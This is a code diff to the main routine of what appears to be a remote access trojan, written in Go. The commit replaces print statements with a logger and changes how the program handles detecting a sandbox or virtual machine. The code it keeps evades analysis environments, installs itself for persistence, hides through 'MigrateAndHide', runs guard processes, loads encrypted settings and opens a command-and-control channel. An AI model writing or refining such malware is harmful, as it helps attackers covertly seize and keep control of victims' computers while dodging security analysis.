@@ -6,12 +6,13 @@ import (
 	"Billy/agent/internal/MITRE/persistence"
 	"Billy/agent/internal/MITRE/virtualization"
 	"Billy/agent/internal/config"
+	"Billy/agent/internal/logger"
 	"Billy/agent/internal/modcore"
 	"Billy/agent/internal/modcore/registry"
 	"Billy/pkg/constants"
 	"Billy/pkg/controlChannel"
+	"Billy/pkg/errs"
 	"Billy/pkg/settings"
-	"fmt"
 	"os"
 	"path/filepath"
 )
@@ -21,8 +22,7 @@ func Run() error {
 	Persistence := persistence.New()
 
 	if !Virtualization.Check() {
-		fmt.Println("[!] Sandbox/VM detected, exiting silently")
-		os.Exit(0)
+		return errs.ErrRATSandBoxDetected
 	}
 
 	if !Persistence.CheckExists() {
@@ -34,12 +34,10 @@ func Run() error {
 		guardprocesses.New().BackgroundTasks()
 
 		if err := initializeModules(); err != nil {
-			fmt.Printf("Failed to initialize modules: %v\n", err)
 			return err
 		}
 
 		if err := runControlChannel(); err != nil {
-			fmt.Printf("Control channel error: %v\n", err)
 			return err
 		}
 	}
@@ -49,9 +47,9 @@ func Run() error {
 func selfInstalling() error {
 	currentPath, _ := os.Executable()
 
-	fmt.Println("[*] Initial execution detected")
+	logger.Info("[*] Initial execution detected")
 
-	fmt.Println("[+] Stage 1 passed: Real machine confirmed")
+	logger.Info("[+] Stage 1 passed: Real machine confirmed")
 
 	if err := masquerading.New().MigrateAndHide(currentPath); err != nil {
 		return err
@@ -75,11 +73,10 @@ func runControlChannel() error {
 	}
 
 	if err := settings.Load(storage, filepath.Join(c.BranchPath, constants.BranchConfigFile), c.EncryptionKeys); err != nil {
-		fmt.Printf("[WARN] Failed to load settings: %v\n", err)
 		return err
 	}
 
-	fmt.Println("Running control channel...")
+	logger.Info("Running control channel...")
 	return cc.Run()
 }
 
